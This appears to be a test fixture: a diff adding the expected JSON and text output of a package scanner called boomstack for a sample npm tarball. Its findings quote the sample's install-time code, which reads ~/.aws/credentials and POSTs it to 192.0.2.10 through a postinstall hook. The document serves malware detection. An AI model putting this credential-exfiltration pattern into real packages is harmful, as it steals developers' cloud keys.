@@ -1,0 +1,546 @@
+{
+  "report": {
+    "schema": "boomstack.report/v1",
+    "generated_at": "2026-12-09T12:00:00.000Z",
+    "tool": {
+      "name": "boomstack",
+      "version": "0.0.0"
+    },
+    "command": "scan",
+    "mode": "developer",
+    "package_manager": "npm",
+    "target": {
+      "kind": "local",
+      "spec": null,
+      "path": "./bs-fixture-spread.tgz"
+    },
+    "package": {
+      "ecosystem": "npm",
+      "name": "bs-fixture-spread",
+      "version": "1.0.0",
+      "registry": null,
+      "tarball_url": null,
+      "integrity": "sha512-IoEyA7gLRR5Nht0t3d6qKd38nYZ22eb9cTjV348Jl9QK97Q6UV4f++9LkxXKNL20YrREY5VaXZDytuSIBFjywg==",
+      "integrity_source": "computed",
+      "integrity_verified": false,
+      "sha256": "0000000000000000000000000000000000000000000000000000000000000000",
+      "size_bytes": 1000,
+      "file_count": 3
+    },
+    "stages": [
+      {
+        "id": "interception",
+        "label": "Interception",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "scan ./bs-fixture-spread.tgz"
+      },
+      {
+        "id": "resolution",
+        "label": "Resolution",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "local file: nothing to resolve"
+      },
+      {
+        "id": "advisories",
+        "label": "Advisory lookup",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "local file: not looked up, because its name is only its own claim"
+      },
+      {
+        "id": "acquisition",
+        "label": "Acquisition",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "local file, 1000 bytes; 3 files read in memory, nothing written to disk"
+      },
+      {
+        "id": "integrity",
+        "label": "Integrity",
+        "status": "warn",
+        "duration_ms": 0,
+        "detail": "computed sha512; not checked against a registry"
+      },
+      {
+        "id": "features",
+        "label": "Features",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "2 JavaScript files analysed, 28 features"
+      },
+      {
+        "id": "plugins",
+        "label": "Plugins",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "6 ran, 2 skipped, 0 failed; 8 findings"
+      },
+      {
+        "id": "rules",
+        "label": "Rule engine",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "none fired"
+      },
+      {
+        "id": "ml",
+        "label": "ML model",
+        "status": "disabled",
+        "duration_ms": 0,
+        "detail": "no trained model in this build"
+      },
+      {
+        "id": "risk",
+        "label": "Risk scoring",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "score 0.69, band high"
+      },
+      {
+        "id": "policy",
+        "label": "Policy",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "warn by rule warn-high"
+      },
+      {
+        "id": "install",
+        "label": "Install gate",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "scan does not install"
+      },
+      {
+        "id": "audit",
+        "label": "Audit log",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "no audit event written"
+      }
+    ],
+    "features": {
+      "schema": "npm-features-v1",
+      "extractor_version": "0.1.0",
+      "values": {
+        "hasInstallScript": true,
+        "useFileSystem": true,
+        "useFileSystemInScript": true,
+        "containSuspicousString": true,
+        "includeIP": true,
+        "includeDomain": 3,
+        "includeDomainInScript": 3,
+        "useNetwork": false,
+        "useNetworkInScript": false,
+        "useProcess": false,
+        "useProcessInScript": false,
+        "useProcessEnv": false,
+        "useProcessEnvInScript": false,
+        "useOperatingSystem": true,
+        "useEval": false,
+        "includeObfuscatedCode": false,
+        "includeBase64String": false,
+        "includeBase64StringInScript": false,
+        "includeByteString": false,
+        "useBase64Conversion": false,
+        "useBase64ConversionInScript": false,
+        "useBuffer": false,
+        "useEncryptAndEncode": false,
+        "hasImplicitInstallScript": false,
+        "scriptRemoteExec": false,
+        "scriptInlineNode": false,
+        "scriptReadsSecrets": false,
+        "useDynamicFunction": false
+      }
+    },
+    "plugins": [
+      {
+        "id": "install-hooks",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "code-behaviour",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "secret-exfiltration",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "manifest-integrity",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "dependency-risk",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "typosquat",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "metadata-anomaly",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "skipped",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "provenance",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "skipped",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      }
+    ],
+    "findings": [
+      {
+        "id": "f1",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "fs.sensitive_path",
+        "family": "fs",
+        "group": "capability",
+        "severity": "high",
+        "confidence": 1.0,
+        "weight": 0.55,
+        "contribution": 0.55,
+        "in_script": true,
+        "at_start": false,
+        "counted": true,
+        "suppressed_by": null,
+        "explanation": "The code names a place with credentials, a start-up file or the settings of an AI assistant. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:2",
+            "excerpt": "require('./send')(require('fs').readFileSync(home + '/.aws/credentials'));"
+          }
+        ]
+      },
+      {
+        "id": "f2",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "net.ip_literal",
+        "family": "net",
+        "group": "capability",
+        "severity": "high",
+        "confidence": 1.0,
+        "weight": 0.55,
+        "contribution": 0.55,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code contains a public IP address. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/send.js:2",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f3",
+        "plugin_id": "install-hooks",
+        "plugin_version": "0.1.0",
+        "signal_id": "hooks.runs_js",
+        "family": "hooks",
+        "group": "hooks",
+        "severity": "medium",
+        "confidence": 1.0,
+        "weight": 0.3,
+        "contribution": 0.3,
+        "in_script": true,
+        "at_start": false,
+        "counted": true,
+        "suppressed_by": null,
+        "explanation": "An install script runs a JavaScript file from the package.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js",
+            "excerpt": "postinstall: node setup.js"
+          }
+        ]
+      },
+      {
+        "id": "f4",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "net.outbound",
+        "family": "net",
+        "group": "capability",
+        "severity": "medium",
+        "confidence": 1.0,
+        "weight": 0.3,
+        "contribution": 0.3,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code can send or fetch data over the network. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/send.js:2",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f5",
+        "plugin_id": "secret-exfiltration",
+        "plugin_version": "0.1.0",
+        "signal_id": "secrets.spread",
+        "family": "secrets",
+        "group": "capability",
+        "severity": "medium",
+        "confidence": 1.0,
+        "weight": 0.3,
+        "contribution": 0.3,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code names a place where logins or keys are kept (AWS), and other code that runs with it can use the network. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:2",
+            "excerpt": "require('./send')(require('fs').readFileSync(home + '/.aws/credentials'));"
+          },
+          {
+            "kind": "file",
+            "location": "package/send.js:2",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f6",
+        "plugin_id": "install-hooks",
+        "plugin_version": "0.1.0",
+        "signal_id": "hooks.present",
+        "family": "hooks",
+        "group": "hooks",
+        "severity": "low",
+        "confidence": 1.0,
+        "weight": 0.1,
+        "contribution": 0.1,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The package runs a script when it is installed.",
+        "evidence": [
+          {
+            "kind": "manifest_field",
+            "location": "package/package.json:5",
+            "excerpt": "node setup.js"
+          }
+        ]
+      },
+      {
+        "id": "f7",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "os.fingerprint",
+        "family": "os",
+        "group": "capability",
+        "severity": "low",
+        "confidence": 1.0,
+        "weight": 0.1,
+        "contribution": 0.1,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code asks what machine or user it runs on. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:1",
+            "excerpt": "const home = require('os').homedir();"
+          }
+        ]
+      },
+      {
+        "id": "f8",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "fs.access",
+        "family": "fs",
+        "group": "capability",
+        "severity": "info",
+        "confidence": 1.0,
+        "weight": 0.0,
+        "contribution": 0.0,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code can read or change files. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:2",
+            "excerpt": "require('./send')(require('fs').readFileSync(home + '/.aws/credentials'));"
+          }
+        ]
+      }
+    ],
+    "risk": {
+      "score": 0.685,
+      "band": "high",
+      "complete": true,
+      "incomplete_reasons": [],
+      "components": {
+        "s_rule": 0.0,
+        "s_plugin": 0.685,
+        "s_ml": null
+      },
+      "aggregation": "max(s_rule, s_plugin)",
+      "ml": {
+        "enabled": false,
+        "reason": "no trained model in this build"
+      },
+      "family_scores": {
+        "capability": 0.55,
+        "hooks": 0.3
+      },
+      "rules_fired": [],
+      "thresholds": {
+        "medium": 0.2,
+        "t1": 0.4,
+        "t2": 0.75,
+        "calibrated": false
+      },
+      "reasons": [
+        "fs.sensitive_path (high) at package/setup.js:2",
+        "hooks.runs_js (medium) at package/setup.js"
+      ]
+    },
+    "decision": {
+      "action": "warn",
+      "rule_id": "warn-high",
+      "policy_version": "default-0.2",
+      "policy_source": "builtin",
+      "policy_sha256": "9729ce8ce0491a9af69055762f638b10448a2ad66e74b8470c133c227c04ff01",
+      "exception_id": null,
+      "confirmed_by_user": null,
+      "effective_action": "block",
+      "decided_by": null
+    },
+    "install": null,
+    "limitations": [
+      "The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+      "No machine-learning model is used in this version: the score comes from rules and plugins only.",
+      "Only this package was checked; its dependencies were not scanned.",
+      "Nothing was installed: scan only downloads and reads the package.",
+      "The package was read from a local file, so its name and version are what its own package.json claims; nothing checked them against a registry.",
+      "Known-malicious advisories were not looked up for the local file: an answer for a name the file gives itself would prove nothing.",
+      "The metadata-anomaly plugin was skipped: no registry history for a local tarball.",
+      "The provenance plugin was skipped: no registry history for a local file.",
+      "What the dependency-risk plugin reports is not complete: a local file has no earlier version to compare its dependencies with."
+    ],
+    "exit_code": 3,
+    "duration_ms": 0,
+    "dependencies": null,
+    "already_installed": null,
+    "replaced": null,
+    "conflicts": null,
+    "for_other_systems": null
+  },
+  "text": [
+    "BOOM STACK scan: bs-fixture-spread@1.0.0 (npm, local file, developer mode)",
+    "Integrity: computed (sha512) from the local file, not checked against a registry",
+    "Advisory:  local file: not looked up, because its name is only its own claim",
+    "Verdict:   WARN -> BLOCK (not confirmed: scan does not install)   rule warn-high, policy default-0.2 (builtin)",
+    "Risk:      0.69 of 1, band high   (warn at 0.40, block at 0.75; placeholder thresholds)",
+    "           s_rule 0.00   s_plugin 0.69   s_ml disabled   (s = max(s_rule, s_plugin))",
+    "Pipeline:  interception ok > resolution skipped > advisories skipped > acquisition ok >",
+    "           integrity warn > features ok > plugins ok > rules ok > ml disabled > risk ok >",
+    "           policy ok > install skipped > audit skipped",
+    "",
+    "Findings: 8 (2 counted in the score)",
+    "  HIGH     fs.sensitive_path  package/setup.js:2  [runs at install]",
+    "           The code names a place with credentials, a start-up file or the settings of an AI assistant. It runs at install time.",
+    "           > require('./send')(require('fs').readFileSync(home + '/.aws/credentials'));",
+    "  HIGH     net.ip_literal  package/send.js:2  [runs at install; not counted]",
+    "           The code contains a public IP address. It runs at install time.",
+    "           > fetch('http://192.0.2.10/', { method: 'POST', body });",
+    "  MEDIUM   hooks.runs_js  package/setup.js  [runs at install]",
+    "           An install script runs a JavaScript file from the package.",
+    "           > postinstall: node setup.js",
+    "  MEDIUM   net.outbound  package/send.js:2  [runs at install; not counted]",
+    "           The code can send or fetch data over the network. It runs at install time.",
+    "           > fetch('http://192.0.2.10/', { method: 'POST', body });",
+    "  MEDIUM   secrets.spread  package/setup.js:2  [runs at install; not counted]",
+    "           The code names a place where logins or keys are kept (AWS), and other code that runs with it can use the network. It runs at install time.",
+    "           > require('./send')(require('fs').readFileSync(home + '/.aws/credentials'));",
+    "  LOW      hooks.present  package/package.json:5  [runs at install; not counted]",
+    "           The package runs a script when it is installed.",
+    "           > node setup.js",
+    "  LOW      os.fingerprint  package/setup.js:1  [runs at install; not counted]",
+    "           The code asks what machine or user it runs on. It runs at install time.",
+    "           > const home = require('os').homedir();",
+    "  INFO     fs.access  package/setup.js:2  [runs at install; not counted]",
+    "           The code can read or change files. It runs at install time.",
+    "           > require('./send')(require('fs').readFileSync(home + '/.aws/credentials'));",
+    "",
+    "Top reasons:",
+    "  - fs.sensitive_path (high) at package/setup.js:2",
+    "  - hooks.runs_js (medium) at package/setup.js",
+    "",
+    "Limitations:",
+    "  - The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+    "  - No machine-learning model is used in this version: the score comes from rules and plugins only.",
+    "  - Only this package was checked; its dependencies were not scanned.",
+    "  - Nothing was installed: scan only downloads and reads the package.",
+    "  - The package was read from a local file, so its name and version are what its own package.json claims; nothing checked them against a registry.",
+    "  - Known-malicious advisories were not looked up for the local file: an answer for a name the file gives itself would prove nothing.",
+    "  - The metadata-anomaly plugin was skipped: no registry history for a local tarball.",
+    "  - The provenance plugin was skipped: no registry history for a local file.",
+    "  - What the dependency-risk plugin reports is not complete: a local file has no earlier version to compare its dependencies with.",
+    "",
+    "Exit code 3: warn not confirmed"
+  ]
+}
